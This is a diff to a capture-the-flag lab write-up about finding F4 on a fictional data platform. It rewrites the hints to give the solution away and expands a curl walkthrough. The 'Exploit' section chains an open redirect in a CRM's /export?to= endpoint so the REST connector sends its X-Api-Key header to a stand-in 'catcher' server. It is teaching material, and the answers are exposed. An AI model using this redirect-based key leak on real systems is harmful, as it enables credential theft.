@@ -7,13 +7,13 @@
 These are the challenge's hints from CTFd, smallest first. Open one, try again, and only then open the next: everything after this section gives the solution away.
 
 ??? tip "Hint 1 (20 points in CTFd)"
-    Where does the connector send the key when the API redirects?
+    Marketing may preview the REST connections `crm-sandbox` and `crm-prod`. Preview the locator `export` on one of them and read the CRM's answer, then read how `services/engine/engine/connectors/rest.py` sends the key.
 
 ??? tip "Hint 2 (50 points in CTFd)"
-    Look at `/export` of the CRM API and how the path is built.
+    The CRM's `/export?to=` answers with a redirect to wherever `to` points. The REST connector follows redirects, and `crm-prod` sends its key as a default `X-Api-Key` header, so the key goes along to the redirect's target.
 
 ??? tip "Hint 3 (100 points in CTFd)"
-    Make the connector end up at `catcher`.
+    Preview `export?to=http://catcher:9000/loot` on `crm-prod`, then read what the request catcher received (its page on port 9000, or `/_requests`). The `x-api-key` header is the flag.
 
 <dl class="finding">
 <dt>Finding</dt><dd>F4</dd>
@@ -86,14 +86,26 @@ absolute URL replaces it:
 
 ## Normal behaviour
 
-Sign in as Mila (see [Welcome](00-welcome.md)):
+### Sign in as Mila
+
+Take Mila's password from her notes ([Welcome](00-welcome.md)) and trade it for a session token.
+The next commands send that token along:
 
 ```bash
 PIPELYN=http://pipelyn.localhost:8080
 MILA_PASSWORD=$(sed -n 's/^- Password: //p' player/generated/notes-mila.md)
 MILA=$(curl -s "$PIPELYN/api/v1/auth/login" -H 'Content-Type: application/json' \
   -d "{\"email\": \"mila@hoppa.ctf\", \"password\": \"$MILA_PASSWORD\"}" | jq -r .token)
+echo "token: ${MILA:0:16}..."
 ```
+
+```text
+token: eyJhbGciOiJIUzI1...
+```
+
+If it says `null`, the password did not arrive: run the commands in the lab's folder.
+
+### List the CRM connections
 
 Marketing sees two CRM connections, shared by Finance. Their secrets are never in the response:
 
@@ -106,6 +118,8 @@ curl -s "$P" -H "Authorization: Bearer $MILA" | jq -c '.[] | select(.type == "re
 {"name":"crm-prod","config":{"baseUrl":"http://crm:8080","auth":"header","headerName":"X-Api-Key"}}
 {"name":"crm-sandbox","config":{"baseUrl":"http://crm:8080/sandbox","auth":"bearer"}}
 ```
+
+### Preview the CRM
 
 A preview reads the CRM through the connection:
 
@@ -123,6 +137,8 @@ preview "$PROD" 'customers?segment=newsletter' | jq -c '{path, columns, rows: (.
 {"path":"http://crm:8080/customers?segment=newsletter","columns":["id","name","email","city","segment","opted_in","since"],"rows":20}
 ```
 
+### List the CRM's endpoints
+
 The CRM's index lists its endpoints, among them the export:
 
 ```bash
@@ -137,6 +153,8 @@ GET  /export?to=downloads/customers.json  Starts a customer export and redirects
 GET  /downloads/customers.json  The latest customer export
 ```
 
+### Try a locator with its own host
+
 A locator with its own host does not leave the CRM; it becomes a path on it:
 
 ```bash
@@ -148,6 +166,8 @@ preview "$PROD" http://catcher:9000/direct | jq -c .
 ```
 
 ## Exploit
+
+### Send the export to the catcher, through `crm-sandbox`
 
 The request catcher plays a server on the internet. Inside the platform it is `catcher:9000`; you
 read what it received at <http://pipelyn.localhost:9000>. Ask the CRM for an export that "lives" on
@@ -170,8 +190,12 @@ curl -s "$CATCHER/_requests" | jq '[.[] | select(.path == "/from-sandbox")][0].h
 }
 ```
 
-The connector followed the redirect, but the bearer token did not come along. Now the same through
-`crm-prod`:
+The connector followed the redirect, but the bearer token did not come along: the HTTP client drops
+`Authorization` when it moves to another host.
+
+### Do the same through `crm-prod`
+
+This connection sends its key in a header of its own, `X-Api-Key`:
 
 ```bash
 preview "$PROD" 'export?to=http://catcher:9000/from-crm-prod' | jq -c '{path}'
